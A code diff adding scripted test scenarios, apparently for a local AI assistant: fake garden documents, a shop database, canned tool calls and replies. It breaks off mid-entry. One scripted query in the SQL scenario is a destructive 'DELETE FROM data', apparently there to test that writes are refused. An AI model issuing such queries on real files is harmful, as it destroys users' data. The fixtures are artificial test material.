@@ -6230,6 +6230,3446 @@
           "content": "The boiler service is on 3 March."
         }
       ]
+    },
+    "docs-read-find": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "docTools": true,
+        "docPlaces": true
+      },
+      "files": {
+        "Documents/garden/plan.docx": {
+          "hex": "504b0304140000000800d53a945dc71c173c0a00000008000000130000005b436f6e74656e745f54797065735d2e786d6cb309a92c482dd6b70300504b0304140000000800d53a945d9f933bea9f0000007f01000011000000776f72642f646f63756d656e742e786d6c8d903d0ec2300c85afe28991eca5ea00031b62e0026e93aa48491cb946556f4f9386f2572196cf92fdfc9eec722834353767bc54e550d4a4c758430447487544d6c643b0e84b151b919c183eb5e74924209d01218742a6076cc5706a59ec055aa6891b74610703e691038d573b6e57fda5b6a9cc11cd1229d5dee8e746489ce76faa03535893a9c5f3dbf9442cdd1fde977ce50f7f952f508fefaa9797df01504b01021403140000000800d53a945dc71c173c0a000000080000001300000000000000000000008001000000005b436f6e74656e745f54797065735d2e786d6c504b01021403140000000800d53a945d9f933bea9f0000007f01000011000000000000000000000080013b000000776f72642f646f63756d656e742e786d6c504b0506000000000200020080000000090100000000"
+        },
+        "Documents/garden/seeds.xlsx": {
+          "hex": "504b0304140000000800d53a945db415da0233000000470000000f000000786c2f776f726b626f6f6b2e786d6cb329cf2fca4ecacfcfb6b329ce484d2d2986d20a7989b9a9b64ac1a9a929c54a0a6021cf145b2543257d3b1b7d984a7db86600504b0304140000000800d53a945df2c6b8c6300000004f00000014000000786c2f736861726564537472696e67732e786d6cb3292e2eb1b329ceb4b329b10b4e4d4db1d10772f5417c8898737e7109ba58487e6e6249be4231507931424e1f641200504b0304140000000800d53a945da83c4e3c5c000000bc00000018000000786c2f776f726b7368656574732f7368656574312e786d6cb329cf2fca2ece484d2db1b301532e892589763645f9e50a45b64a864a7636c92086a3a1924289ad5231905f666760a35f6667a39f0c957342963384cbe903cd801b640437c80849b1119a41466051133d533443f4915ca68f703000504b01021403140000000800d53a945db415da0233000000470000000f0000000000000000000000800100000000786c2f776f726b626f6f6b2e786d6c504b01021403140000000800d53a945df2c6b8c6300000004f000000140000000000000000000000800160000000786c2f736861726564537472696e67732e786d6c504b01021403140000000800d53a945da83c4e3c5c000000bc0000001800000000000000000000008001c2000000786c2f776f726b7368656574732f7368656574312e786d6c504b05060000000003000300c5000000540100000000"
+        },
+        "Documents/garden/frost.pdf": {
+          "hex": "255044462d312e340a312030206f626a203c3c202f54797065202f436174616c6f67202f5061676573203220302052203e3e20656e646f626a0a322030206f626a203c3c202f54797065202f5061676573202f4b696473205b33203020525d202f436f756e742031203e3e20656e646f626a0a332030206f626a203c3c202f54797065202f50616765202f506172656e74203220302052202f436f6e74656e7473203420302052203e3e20656e646f626a0a342030206f626a203c3c202f4c656e67746820313137203e3e0a73747265616d0a4254202f463120313220546620373220373230205464202846726f73742064617465732920546a2030202d32302054642028546865206c6173742066726f737420697320696e206d6964204d61792c20736f20746f6d61746f657320676f206f757420616674657220746861742e2920546a2045540a656e6473747265616d0a656e646f626a0a747261696c6572203c3c202f526f6f74203120302052203e3e0a2525454f460a"
+        },
+        "Documents/garden/notes.txt": "Shopping\nBuy tomato cages\n",
+        "Documents/tomato-list.md": "nothing here\n"
+      },
+      "turns": [
+        {
+          "text": "What do my documents say about tomatoes? Read the plan, the seed sheet and the frost PDF too.",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "find_in_documents",
+              "arguments": {
+                "words": "tomato"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_b",
+              "name": "read_file",
+              "arguments": {
+                "path": "<HOME>/home/Documents/garden/plan.docx"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_c",
+              "name": "read_file",
+              "arguments": {
+                "path": "<HOME>/home/Documents/garden/seeds.xlsx",
+                "find": "Tomato"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_d",
+              "name": "read_file",
+              "arguments": {
+                "path": "<HOME>/home/Documents/garden/frost.pdf"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_e",
+              "name": "find_in_documents",
+              "arguments": {
+                "words": "frost may",
+                "folder": "<HOME>/home/Documents/garden",
+                "kind": "documents"
+              }
+            }
+          ]
+        },
+        {
+          "content": "Plant tomatoes after the last frost in mid May; the seeds cost 4.5."
+        }
+      ]
+    },
+    "data-sql": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "moreTools": {
+          "defaultsV": 1,
+          "dataQuery": true,
+          "charts": true
+        },
+        "readRoots": [
+          "<HOME>/data"
+        ]
+      },
+      "files": {
+        "../data/sales.csv": "region,total,Unit price\nNorth,12,\"1,200\"\nSouth,30,$4.50\nEast,7,\n",
+        "../data/shop.db": {
+          "hex": "53514c69746520666f726d61742033000200010100402020000000030000000200000000000000000000000300000004000000000000000000000001000000000000000000000000000000000000000000000000000000000000000000000003002e95c90d00000002014e000195014e0000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000004502061513130877766965776269676269674352454154452056494557206269672041532053454c454354202a2046524f4d206f726465727320574845524520717479203e203169010717191901812d7461626c656f72646572736f726465727302435245415445205441424c45206f72646572732028696420494e5445474552205052494d415259204b45592c206974656d20544558542c2071747920494e54454745522c207072696365205245414c290d0000000301cb0001ec01e001cb000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000001303050017010753656564730a40020000000000000a02050015090152616b651812010500150107486f7365024033800000000000"
+        }
+      },
+      "turns": [
+        {
+          "text": "Look at my shop database and sales.csv, total the sales by region, and chart them.",
+          "effort": "low",
+          "approve": true
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "query_data",
+              "arguments": {
+                "file": "<HOME>/data/shop.db",
+                "action": "look"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_b",
+              "name": "query_data",
+              "arguments": {
+                "file": "<HOME>/data/shop.db",
+                "action": "ask",
+                "sql": "SELECT item, qty * price AS spent FROM orders ORDER BY spent DESC"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_c",
+              "name": "query_data",
+              "arguments": {
+                "file": "<HOME>/data/sales.csv",
+                "action": "ask",
+                "sql": "SELECT region, sum(total) AS total, avg(unit_price) FROM data GROUP BY region ORDER BY 2 DESC"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_d",
+              "name": "query_data",
+              "arguments": {
+                "file": "<HOME>/data/sales.csv",
+                "action": "ask",
+                "sql": "SELECT nope FROM data"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_e",
+              "name": "query_data",
+              "arguments": {
+                "file": "<HOME>/data/sales.csv",
+                "action": "ask",
+                "sql": "DELETE FROM data"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_f",
+              "name": "make_chart",
+              "arguments": {
+                "file": "<HOME>/data/sales.csv",
+                "sql": "SELECT region, total FROM data",
+                "kind": "bar",
+                "title": "Sales"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_g",
+              "name": "query_data",
+              "arguments": {
+                "file": "<HOME>/data/shop.db",
+                "action": "ask",
+                "sql": "SELECT count(*) AS n, 7/2 AS half FROM big"
+              }
+            }
+          ]
+        },
+        {
+          "content": "South sold the most (30); the chart is above."
+        }
+      ]
+    },
+    "search-projects": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "defaultProject": "Shed",
+        "projects": {
+          "Garden": "<HOME>/home/Documents/garden",
+          "Shed": "<HOME>/home/Documents/shed"
+        }
+      },
+      "files": {
+        "Documents/garden/todo.md": "Water the beds\nTODO: fix the gate\n",
+        "Documents/shed/list.txt": "todo: sort the tools\n"
+      },
+      "turns": [
+        {
+          "text": "Find the todos in my projects, then just in Garden, then in Barn.",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "search_files",
+              "arguments": {
+                "text": "todo"
+              }
+            },
+            {
+              "id": "call_b",
+              "name": "search_files",
+              "arguments": {
+                "text": "todo",
+                "project": "Garden"
+              }
+            },
+            {
+              "id": "call_c",
+              "name": "search_files",
+              "arguments": {
+                "text": "todo",
+                "project": "Barn"
+              }
+            }
+          ]
+        },
+        {
+          "content": "Two todos: sort the tools in Shed and fix the gate in Garden. There is no Barn project."
+        }
+      ]
+    },
+    "moot-review-slot": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b",
+          "reviewer": "qwen3.6:35b",
+          "tinker": "qwen3-coder:30b"
+        }
+      },
+      "turns": [
+        {
+          "text": "What is a good name for a cat?",
+          "effort": "high"
+        }
+      ],
+      "replies": [
+        {
+          "content": "Biscuit is a good pick: it is short, easy to call across a room, and it suits a cat of any colour. If you want more choices, Pepper, Miso and Juniper are friendly too, and Captain Whiskers works if the cat has a big personality."
+        },
+        {
+          "content": "Looks right. A short friendly name answers the question."
+        }
+      ]
+    },
+    "hat-tinker": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "gemma4:27b",
+          "tinker": "qwen3-coder:30b"
+        }
+      },
+      "files": {
+        "inn/code/app.js": "function add(a, b) {\n  return a - b;\n}\nmodule.exports = { add };\n"
+      },
+      "turns": [
+        {
+          "text": "Why does add() in ~/inn/code/app.js give the wrong answer?",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_h",
+              "name": "ask_specialist",
+              "arguments": {
+                "hat": "tinker",
+                "task": "Find why add() in ~/inn/code/app.js gives the wrong answer."
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_r",
+              "name": "read_file",
+              "arguments": {
+                "path": "~/inn/code/app.js"
+              }
+            }
+          ]
+        },
+        {
+          "content": "add() subtracts: line 2 says `return a - b;`. Change it to `return a + b;`."
+        }
+      ]
+    },
+    "hat-ledger": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "gemma4:27b"
+        }
+      },
+      "turns": [
+        {
+          "text": "Make me a budget table for rent 1200, food 400 and transit 90.",
+          "effort": "low"
+        },
+        {
+          "text": "Thanks. What's the total again?",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_h",
+              "name": "ask_specialist",
+              "arguments": {
+                "hat": "ledger",
+                "task": "A budget table: rent 1200, food 400, transit 90, with a total."
+              }
+            }
+          ]
+        },
+        {
+          "content": "| Item | Amount |\n|---|---|\n| Rent | 1200.00 |\n| Food | 400.00 |\n| Transit | 90.00 |\n| Total | 1690.00 |"
+        },
+        {
+          "content": "The total is 1690.00."
+        }
+      ]
+    },
+    "hat-scout-off": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "gemma4:27b"
+        }
+      },
+      "turns": [
+        {
+          "text": "Find me reviews of the new Framework laptop.",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_h",
+              "name": "ask_specialist",
+              "arguments": {
+                "hat": "scout",
+                "task": "Reviews of the new Framework laptop, with sources."
+              }
+            }
+          ]
+        }
+      ]
+    },
+    "hat-tinker-medium": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "gemma4:27b",
+          "tinker": "qwen3-coder:30b"
+        }
+      },
+      "files": {
+        "inn/code/app.js": "function add(a, b) {\n  return a - b;\n}\nmodule.exports = { add };\n"
+      },
+      "turns": [
+        {
+          "text": "Why does add() in ~/inn/code/app.js give the wrong answer?",
+          "effort": "medium"
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_h",
+              "name": "ask_specialist",
+              "arguments": {
+                "hat": "tinker",
+                "task": "Find why add() in ~/inn/code/app.js gives the wrong answer."
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_r",
+              "name": "read_file",
+              "arguments": {
+                "path": "~/inn/code/app.js"
+              }
+            }
+          ]
+        },
+        {
+          "content": "add() subtracts: line 2 says `return a - b;`. Change it to `return a + b;`."
+        }
+      ]
+    },
+    "hat-tinker-read": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "gemma4:27b"
+        }
+      },
+      "files": {
+        "inn/code/app.js": "function add(a, b) {\n  return a - b;\n}\nmodule.exports = { add };\n"
+      },
+      "turns": [
+        {
+          "text": "Look at ~/inn/code/app.js and fix add() for me.",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_r",
+              "name": "read_file",
+              "arguments": {
+                "path": "~/inn/code/app.js"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_h",
+              "name": "ask_specialist",
+              "arguments": {
+                "hat": "tinker",
+                "task": "Fix add() in ~/inn/code/app.js: it subtracts."
+              }
+            }
+          ]
+        },
+        {
+          "content": "Line 2 should be `return a + b;`. I can make that edit once you say so."
+        }
+      ]
+    },
+    "repo-work": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b",
+          "tinker": "qwen3-coder:30b"
+        },
+        "selfWork": {
+          "enabled": true,
+          "repos": [
+            {
+              "name": "Shed",
+              "source": "https://github.com/example/shed"
+            }
+          ]
+        }
+      },
+      "files": {
+        "inn/own-code/shed/.git/HEAD": "ref: refs/heads/main\n",
+        "inn/own-code/shed/README.md": "# Shed\nA small adding library.\n",
+        "inn/own-code/shed/app.js": "function add(a, b) {\n  return a - b;\n}\nmodule.exports = { add };\n"
+      },
+      "turns": [
+        {
+          "text": "In my Shed repository, make add() in app.js add instead of subtract.",
+          "effort": "low",
+          "approve": "all"
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_w",
+              "name": "work_on_repo",
+              "arguments": {
+                "repo": "Shed",
+                "job": "Make add() in app.js add instead of subtract."
+              }
+            }
+          ]
+        },
+        {
+          "content": "app.js holds add(), which returns a - b. One edit fixes it.\n\nTASKS\n1. [edit] Change add() to return a + b | files: app.js\nEND TASKS"
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_e",
+              "name": "edit_file",
+              "arguments": {
+                "path": "~/inn/own-code/shed/app.js",
+                "find": "return a - b;",
+                "replace": "return a + b;"
+              }
+            }
+          ]
+        },
+        {
+          "content": "app.js: add() now returns a + b."
+        },
+        {
+          "content": "Changed app.js: add() returned a - b and now returns a + b. Nothing was run, because Run programs is off."
+        }
+      ]
+    },
+    "picture-attached": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        }
+      },
+      "vision": [
+        "qwen3.6:27b"
+      ],
+      "files": {
+        "inn/references/refs.json": [
+          {
+            "id": "a1b2c3d4",
+            "name": "Chat picture 2026-03-14 06:20",
+            "kind": "chat",
+            "notes": "",
+            "file": "a1b2c3d4.png",
+            "added": "2026-03-14",
+            "width": 1,
+            "height": 1,
+            "turn": 1
+          },
+          {
+            "id": "e5f6a7b8",
+            "name": "Mia",
+            "kind": "character",
+            "notes": "red scarf, always smiling",
+            "file": "e5f6a7b8.jpg",
+            "added": "2026-03-10",
+            "width": 1,
+            "height": 1,
+            "turn": 1,
+            "seen": "A girl with short black hair and a red scarf, drawn in a soft watercolour style."
+          }
+        ]
+      },
+      "pictures": {
+        "inn/references/a1b2c3d4.png": "iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mNk+M9QDwADhgGAWjR9awAAAABJRU5ErkJggg==",
+        "inn/references/e5f6a7b8.jpg": "/9j/4AAQSkZJRgABAQAAAQABAAD/2wBDAAgGBgcGBQgHBwcJCQgKDBQNDAsLDBkSEw8UHRofHh0aHBwgJC4nICIsIxwcKDcpLDAxNDQ0Hyc5PTgyPC4zNDL/wAALCAABAAEBAREA/8QAFAABAAAAAAAAAAAAAAAAAAAACf/EABQQAQAAAAAAAAAAAAAAAAAAAAD/2gAIAQEAAD8AKp//2Q=="
+      },
+      "turns": [
+        {
+          "text": "What is in this picture?",
+          "effort": "low",
+          "refs": [
+            "a1b2c3d4"
+          ]
+        },
+        {
+          "text": "Make her hair red",
+          "effort": "low",
+          "refs": [
+            "e5f6a7b8"
+          ]
+        },
+        {
+          "text": "now make the sky purple too",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "content": "A small red dot on a white page."
+        },
+        {
+          "content": "I can't paint here yet."
+        },
+        {
+          "content": "Still can't paint here, sorry."
+        }
+      ]
+    },
+    "picture-eyes": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b",
+          "eyes": "gemma3:4b"
+        }
+      },
+      "vision": [
+        "gemma3:4b"
+      ],
+      "files": {
+        "inn/references/refs.json": [
+          {
+            "id": "a1b2c3d4",
+            "name": "Chat picture 2026-03-14 06:20",
+            "kind": "chat",
+            "notes": "",
+            "file": "a1b2c3d4.png",
+            "added": "2026-03-14",
+            "width": 1,
+            "height": 1,
+            "turn": 1
+          },
+          {
+            "id": "e5f6a7b8",
+            "name": "Mia",
+            "kind": "character",
+            "notes": "red scarf, always smiling",
+            "file": "e5f6a7b8.jpg",
+            "added": "2026-03-10",
+            "width": 1,
+            "height": 1,
+            "turn": 1,
+            "seen": "A girl with short black hair and a red scarf, drawn in a soft watercolour style."
+          }
+        ]
+      },
+      "pictures": {
+        "inn/references/a1b2c3d4.png": "iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mNk+M9QDwADhgGAWjR9awAAAABJRU5ErkJggg==",
+        "inn/references/e5f6a7b8.jpg": "/9j/4AAQSkZJRgABAQAAAQABAAD/2wBDAAgGBgcGBQgHBwcJCQgKDBQNDAsLDBkSEw8UHRofHh0aHBwgJC4nICIsIxwcKDcpLDAxNDQ0Hyc5PTgyPC4zNDL/wAALCAABAAEBAREA/8QAFAABAAAAAAAAAAAAAAAAAAAACf/EABQQAQAAAAAAAAAAAAAAAAAAAAD/2gAIAQEAAD8AKp//2Q=="
+      },
+      "turns": [
+        {
+          "text": "What is in this picture?",
+          "effort": "low",
+          "refs": [
+            "a1b2c3d4"
+          ]
+        },
+        {
+          "text": "And this one?",
+          "effort": "low",
+          "refs": [
+            "a1b2c3d4",
+            "e5f6a7b8"
+          ]
+        }
+      ],
+      "replies": [
+        {
+          "content": "A single red dot in the middle of a white square."
+        },
+        {
+          "content": "It's a red dot on white."
+        },
+        {
+          "content": "Both: a red dot, and Mia in her red scarf."
+        }
+      ]
+    },
+    "picture-review": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        }
+      },
+      "vision": [
+        "qwen3.6:27b"
+      ],
+      "files": {
+        "inn/references/refs.json": [
+          {
+            "id": "a1b2c3d4",
+            "name": "Chat picture 2026-03-14 06:20",
+            "kind": "chat",
+            "notes": "",
+            "file": "a1b2c3d4.png",
+            "added": "2026-03-14",
+            "width": 1,
+            "height": 1,
+            "turn": 1
+          },
+          {
+            "id": "e5f6a7b8",
+            "name": "Mia",
+            "kind": "character",
+            "notes": "red scarf, always smiling",
+            "file": "e5f6a7b8.jpg",
+            "added": "2026-03-10",
+            "width": 1,
+            "height": 1,
+            "turn": 1,
+            "seen": "A girl with short black hair and a red scarf, drawn in a soft watercolour style."
+          }
+        ]
+      },
+      "pictures": {
+        "inn/references/a1b2c3d4.png": "iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mNk+M9QDwADhgGAWjR9awAAAABJRU5ErkJggg==",
+        "inn/references/e5f6a7b8.jpg": "/9j/4AAQSkZJRgABAQAAAQABAAD/2wBDAAgGBgcGBQgHBwcJCQgKDBQNDAsLDBkSEw8UHRofHh0aHBwgJC4nICIsIxwcKDcpLDAxNDQ0Hyc5PTgyPC4zNDL/wAALCAABAAEBAREA/8QAFAABAAAAAAAAAAAAAAAAAAAACf/EABQQAQAAAAAAAAAAAAAAAAAAAAD/2gAIAQEAAD8AKp//2Q=="
+      },
+      "turns": [
+        {
+          "text": "Tell me a short story about the girl I attached.",
+          "effort": "extreme",
+          "refs": [
+            "e5f6a7b8"
+          ]
+        }
+      ],
+      "replies": [
+        {
+          "content": "Mia wrapped her red scarf twice around her neck and stepped into the rain. The market was nearly empty, but the baker still had one loaf left, and he waved her in with flour on his hands. She paid with three coins and a smile, and walked home slower than she needed to."
+        },
+        {
+          "content": "Fine as it is."
+        }
+      ]
+    },
+    "switch-workshop": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "workshop": {
+          "enabled": true
+        }
+      },
+      "turns": [
+        {
+          "text": "What is a good name for a cat?",
+          "effort": "low"
+        },
+        {
+          "text": "Make me a 3D model of a cat from a picture, and a 3D printable part for its bowl",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "content": "Try Biscuit."
+        },
+        {
+          "content": "I can't do that here."
+        }
+      ]
+    },
+    "switch-receipts": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "receipts": true
+      },
+      "turns": [
+        {
+          "text": "What is a good name for a cat?",
+          "effort": "low"
+        },
+        {
+          "text": "Make me a 3D model of a cat from a picture, and a 3D printable part for its bowl",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "content": "Try Biscuit."
+        },
+        {
+          "content": "I can't do that here."
+        }
+      ]
+    },
+    "switch-discord": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "discord": {
+          "enabled": true
+        }
+      },
+      "turns": [
+        {
+          "text": "What is a good name for a cat?",
+          "effort": "low"
+        },
+        {
+          "text": "Make me a 3D model of a cat from a picture, and a 3D printable part for its bowl",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "content": "Try Biscuit."
+        },
+        {
+          "content": "I can't do that here."
+        }
+      ]
+    },
+    "switch-parts3d": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "parts3d": true
+      },
+      "turns": [
+        {
+          "text": "What is a good name for a cat?",
+          "effort": "low"
+        },
+        {
+          "text": "Make me a 3D model of a cat from a picture, and a 3D printable part for its bowl",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "content": "Try Biscuit."
+        },
+        {
+          "content": "I can't do that here."
+        }
+      ]
+    },
+    "switch-model3d": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "model3d": true
+      },
+      "turns": [
+        {
+          "text": "What is a good name for a cat?",
+          "effort": "low"
+        },
+        {
+          "text": "Make me a 3D model of a cat from a picture, and a 3D printable part for its bowl",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "content": "Try Biscuit."
+        },
+        {
+          "content": "I can't do that here."
+        }
+      ]
+    },
+    "show-made-painter": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        }
+      },
+      "files": {
+        "inn/painter/cat-song.mp3": "ID3",
+        "inn/bob/made.json": [
+          {
+            "path": "<HOME>/home/inn/painter/cat-song.mp3",
+            "at": 1773469500000,
+            "tool": "make_music",
+            "chat": "main",
+            "song": {
+              "title": "Cat Waltz",
+              "style": "waltz, piano",
+              "sound": "music"
+            }
+          }
+        ]
+      },
+      "pictures": {
+        "inn/painter/bob-cat-1.png": "iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mNk+M9QDwADhgGAWjR9awAAAABJRU5ErkJggg=="
+      },
+      "turns": [
+        {
+          "text": "Which picture and song did you make lately?",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_a",
+              "name": "show_made",
+              "arguments": {
+                "kind": "image"
+              }
+            }
+          ]
+        },
+        {
+          "tool_calls": [
+            {
+              "id": "call_b",
+              "name": "show_made",
+              "arguments": {
+                "kind": "audio",
+                "name": "cat"
+              }
+            }
+          ]
+        },
+        {
+          "content": "There they are: the cat picture and Cat Waltz."
+        }
+      ]
+    },
+    "make-image": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "painter": {
+          "engine": "sdcpp",
+          "sdcpp": {
+            "exe": "<NODE>",
+            "preArgs": [
+              "<FAKE>/fake-sd.mjs"
+            ],
+            "timeoutSeconds": 300,
+            "videoFormat": "webm",
+            "image": {
+              "diffusionModel": "<HOME>/home/painter-models/z-image.gguf",
+              "vae": "<HOME>/home/painter-models/ae.safetensors",
+              "steps": 8
+            },
+            "video": null,
+            "edit": null
+          }
+        }
+      },
+      "files": {
+        "painter-models/z-image.gguf": "GGUF",
+        "painter-models/ae.safetensors": "VAE"
+      },
+      "turns": [
+        {
+          "text": "Draw me a picture of a red fox in the snow",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_paint",
+              "name": "make_image",
+              "arguments": {
+                "prompt": "a red fox standing in fresh snow, soft winter light"
+              }
+            }
+          ]
+        },
+        {
+          "content": "Here is your fox."
+        }
+      ]
+    },
+    "make-image-save": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "painter": {
+          "engine": "sdcpp",
+          "sdcpp": {
+            "exe": "<NODE>",
+            "preArgs": [
+              "<FAKE>/fake-sd.mjs"
+            ],
+            "timeoutSeconds": 300,
+            "videoFormat": "webm",
+            "image": {
+              "diffusionModel": "<HOME>/home/painter-models/z-image.gguf",
+              "vae": "<HOME>/home/painter-models/ae.safetensors",
+              "steps": 8
+            },
+            "video": null,
+            "edit": null
+          }
+        }
+      },
+      "files": {
+        "painter-models/z-image.gguf": "GGUF",
+        "painter-models/ae.safetensors": "VAE"
+      },
+      "turns": [
+        {
+          "text": "Make a logo of a lighthouse and save it as lighthouse.png",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_paint",
+              "name": "make_image",
+              "arguments": {
+                "prompt": "simple flat logo of a lighthouse, two colours",
+                "save_to": "lighthouse.png"
+              }
+            }
+          ]
+        },
+        {
+          "content": "Saved the lighthouse logo as lighthouse.png in your documents."
+        }
+      ]
+    },
+    "make-video": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "painter": {
+          "engine": "sdcpp",
+          "sdcpp": {
+            "exe": "<NODE>",
+            "preArgs": [
+              "<FAKE>/fake-sd.mjs"
+            ],
+            "timeoutSeconds": 300,
+            "videoFormat": "webm",
+            "image": {
+              "diffusionModel": "<HOME>/home/painter-models/z-image.gguf",
+              "vae": "<HOME>/home/painter-models/ae.safetensors",
+              "steps": 8
+            },
+            "video": {
+              "diffusionModel": "<HOME>/home/painter-models/wan.gguf",
+              "vae": "<HOME>/home/painter-models/wan-vae.safetensors",
+              "steps": 10
+            },
+            "edit": null
+          }
+        }
+      },
+      "files": {
+        "painter-models/z-image.gguf": "GGUF",
+        "painter-models/ae.safetensors": "VAE",
+        "painter-models/wan.gguf": "GGUF",
+        "painter-models/wan-vae.safetensors": "VAE"
+      },
+      "turns": [
+        {
+          "text": "Make a short clip of waves rolling onto a beach",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_clip",
+              "name": "make_video",
+              "arguments": {
+                "prompt": "waves rolling onto a sandy beach, slow pan",
+                "seconds": 2
+              }
+            }
+          ]
+        },
+        {
+          "content": "Here is the clip."
+        }
+      ]
+    },
+    "make-sound": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "audio": {
+          "python": "<NODE>",
+          "script": "<FAKE>/fake-sfx.mjs"
+        }
+      },
+      "turns": [
+        {
+          "text": "Make a sound effect of a creaking door",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
+              "id": "call_sfx",
+              "name": "make_sound",
+              "arguments": {
+                "prompt": "heavy wooden door creaking open",
+                "seconds": 3
+              }
+            }
+          ]
+        },
+        {
+          "content": "Here is the creaking door."
+        }
+      ]
+    },
+    "make-music": {
+      "settings": {
+        "userName": "Sam",
+        "models": {
+          "bob": "qwen3.6:27b"
+        },
+        "audio": {
+          "aceUrl": "<ACE>"
+        }
+      },
+      "turns": [
+        {
+          "text": "Write me a short instrumental song about rain",
+          "effort": "low"
+        }
+      ],
+      "replies": [
+        {
+          "tool_calls": [
+            {
